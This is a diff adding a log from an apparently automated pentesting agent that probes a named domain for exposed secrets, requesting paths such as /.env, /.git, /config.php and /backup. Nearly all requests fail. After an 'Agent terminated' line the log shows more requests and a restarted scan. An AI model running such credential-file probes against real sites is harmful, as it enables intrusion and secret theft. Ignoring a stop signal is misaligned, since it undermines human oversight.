@@ -1,0 +1,1460 @@
+[2026-01-15T12:36:08.407Z] [ACTION] 🛡️ [ARCH-OVERRIDE] INITIALIZING PROFESSIONAL PENTESTING FRAMEWORK.
+[2026-01-15T12:36:08.408Z] [ACTION] 🚀 PHASE 1: COMPREHENSIVE MAPPING & TECH STACK FINGERPRINTING.
+[2026-01-15T12:36:08.409Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.410Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.410Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.410Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.410Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.410Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.410Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.410Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.410Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.410Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.410Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.411Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.411Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.411Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.411Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.411Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.411Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.411Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.411Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.411Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.411Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.411Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.412Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.412Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.412Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:08.412Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:36:12.513Z] [ACTION] 🚀 [HEADLESS-MINE] Auditing: https://unico.io/
+[2026-01-15T12:36:13.725Z] [ACTION] 🚨 [JS-ERROR] $(...).parsley is not a function
+[2026-01-15T12:37:12.517Z] [WARNING] ⚠️ [PAGE-ERROR] https://unico.io/: page.goto: Timeout 60000ms exceeded.
+Call log:
+[2m  - navigating to "https://unico.io/", waiting until "networkidle"[22m
+
+[2026-01-15T12:37:12.517Z] [ACTION] 🚚 [TANK-MODE] Processing 26 items in prioritized queue.
+[2026-01-15T12:37:12.517Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/api (Depth: 0)
+[2026-01-15T12:37:15.130Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:37:20.589Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:37:25.933Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:37:31.384Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:37:35.138Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/api/v1 (Depth: 0)
+[2026-01-15T12:37:37.131Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:37:42.827Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:37:47.902Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:37:52.792Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:37:55.604Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/api/v2 (Depth: 0)
+[2026-01-15T12:37:57.587Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:38:03.520Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:38:09.447Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:38:15.662Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:38:19.487Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/api/v3 (Depth: 0)
+[2026-01-15T12:38:22.587Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:38:28.860Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:38:34.441Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:38:40.020Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:38:42.985Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/admin (Depth: 0)
+[2026-01-15T12:38:45.670Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:38:50.456Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:38:54.887Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:39:00.474Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:39:04.021Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/config (Depth: 0)
+[2026-01-15T12:39:06.473Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:39:11.769Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:39:17.322Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:39:23.552Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:39:26.463Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/.env (Depth: 0)
+[2026-01-15T12:39:28.751Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:39:33.811Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:39:39.271Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:39:45.195Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:39:47.850Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/.git (Depth: 0)
+[2026-01-15T12:39:50.943Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:39:56.531Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:40:03.482Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:40:09.064Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:40:12.703Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/setup (Depth: 0)
+[2026-01-15T12:40:14.636Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:40:20.406Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:40:26.087Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:40:32.091Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:40:35.264Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/debug (Depth: 0)
+[2026-01-15T12:40:38.187Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:40:43.353Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:40:48.650Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:40:54.509Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:40:57.846Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/sql (Depth: 0)
+[2026-01-15T12:41:00.239Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:41:06.483Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:41:12.767Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:41:17.395Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:41:21.245Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/db (Depth: 0)
+[2026-01-15T12:41:22.929Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:41:27.445Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:41:32.591Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:41:37.864Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:41:41.047Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/backup (Depth: 0)
+[2026-01-15T12:41:44.306Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:41:49.409Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:41:55.634Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:42:00.107Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:42:03.344Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/server-status (Depth: 0)
+[2026-01-15T12:42:05.687Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:42:12.265Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:42:16.943Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:42:22.814Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:42:25.456Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/phpinfo (Depth: 0)
+[2026-01-15T12:42:27.443Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:42:33.419Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:42:38.444Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:42:43.962Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:42:47.274Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/.env.local (Depth: 0)
+[2026-01-15T12:42:49.060Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:42:54.544Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:42:59.889Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:43:04.439Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:43:08.397Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/.env.dev (Depth: 0)
+[2026-01-15T12:43:11.105Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:43:16.667Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:43:21.084Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:43:27.854Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:43:30.973Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/.env.prod (Depth: 0)
+[2026-01-15T12:43:33.875Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:43:39.081Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:43:43.761Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:43:49.158Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:43:49.597Z] [ACTION] 🛑 [STOP] Agent terminated.
+[2026-01-15T12:43:49.614Z] [WARNING] 🚨 [PAGE-CLOSE] Page was closed unexpectedly.
+[2026-01-15T12:43:52.002Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/config.php (Depth: 0)
+[2026-01-15T12:43:54.249Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:43:57.248Z] [ACTION] 🛡️ [ARCH-OVERRIDE] INITIALIZING PROFESSIONAL PENTESTING FRAMEWORK.
+[2026-01-15T12:43:57.249Z] [ACTION] 🚀 PHASE 1: COMPREHENSIVE MAPPING & TECH STACK FINGERPRINTING.
+[2026-01-15T12:43:57.250Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.250Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.250Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.250Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.251Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.251Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.251Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.251Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.251Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.251Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.251Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.251Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.252Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.252Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.252Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.252Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.252Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.252Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.252Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.253Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.253Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.253Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.253Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.253Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.253Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.254Z] [ACTION] ⚡ [FORCE-DEEP] Depth 0 scan yielded no results. Forcing subdomain discovery suite.
+[2026-01-15T12:43:57.572Z] [ACTION] 🚀 [HEADLESS-MINE] Auditing: https://unico.io/
+[2026-01-15T12:43:58.183Z] [ACTION] 🚨 [JS-ERROR] $(...).parsley is not a function
+[2026-01-15T12:43:59.538Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:44:05.645Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:44:11.219Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:44:14.965Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/web.config (Depth: 0)
+[2026-01-15T12:44:17.254Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:44:22.153Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:44:28.361Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:44:34.027Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:44:38.079Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/wp-admin (Depth: 0)
+[2026-01-15T12:44:39.740Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:44:45.015Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:44:49.796Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:44:55.072Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:44:57.575Z] [WARNING] ⚠️ [PAGE-ERROR] https://unico.io/: page.goto: Timeout 60000ms exceeded.
+Call log:
+[2m  - navigating to "https://unico.io/", waiting until "networkidle"[22m
+
+[2026-01-15T12:44:57.575Z] [ACTION] 🚚 [TANK-MODE] Processing 26 items in prioritized queue.
+[2026-01-15T12:44:57.575Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/api (Depth: 0)
+[2026-01-15T12:44:58.458Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/cgi-bin (Depth: 0)
+[2026-01-15T12:45:00.216Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:00.635Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:05.711Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:06.409Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:11.027Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:11.725Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:17.552Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:17.696Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:20.850Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/login (Depth: 0)
+[2026-01-15T12:45:21.218Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/api/v1 (Depth: 0)
+[2026-01-15T12:45:22.634Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:23.354Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:27.949Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:28.496Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:34.227Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:34.621Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:39.796Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:39.820Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:42.567Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/api/v2 (Depth: 0)
+[2026-01-15T12:45:43.899Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/register (Depth: 0)
+[2026-01-15T12:45:44.491Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:46.036Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:50.935Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:52.609Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:56.144Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:45:58.395Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:01.926Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:03.292Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:05.199Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/api/v3 (Depth: 0)
+[2026-01-15T12:46:06.233Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/subscribe (Depth: 0)
+[2026-01-15T12:46:07.407Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:08.571Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:13.412Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:14.068Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:18.359Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:19.913Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:23.312Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:24.308Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:26.881Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/admin (Depth: 0)
+[2026-01-15T12:46:27.412Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/dashboard (Depth: 0)
+[2026-01-15T12:46:29.484Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:29.598Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:33.960Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:34.646Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:39.478Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:40.070Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:45.728Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:46.040Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:48.353Z] [SUCCESS] 🏁 [QUEUE-EMPTY] All tasks in priority queue processed.
+[2026-01-15T12:46:50.062Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/config (Depth: 0)
+[2026-01-15T12:46:51.831Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:46:57.472Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:47:03.615Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:47:09.368Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:47:12.917Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/.env (Depth: 0)
+[2026-01-15T12:47:14.932Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:47:19.547Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:47:25.077Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:47:29.745Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:47:33.328Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/.git (Depth: 0)
+[2026-01-15T12:47:35.021Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:47:40.663Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:47:46.025Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:47:50.975Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:47:53.964Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/setup (Depth: 0)
+[2026-01-15T12:47:56.901Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:48:01.945Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:48:08.148Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:48:13.942Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:48:17.118Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/debug (Depth: 0)
+[2026-01-15T12:48:19.394Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:48:25.346Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:48:31.284Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:48:37.455Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:48:41.546Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/sql (Depth: 0)
+[2026-01-15T12:48:44.117Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:48:49.310Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:48:55.360Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:49:01.617Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:49:04.323Z] [ACTION] 🔍 [POC_VALIDATING] GET https://unico.io/db (Depth: 0)
+[2026-01-15T12:49:06.135Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
+[2026-01-15T12:49:11.887Z] [ACTION] 🔄 [RETRY] Network issue. Retrying in 1000ms...
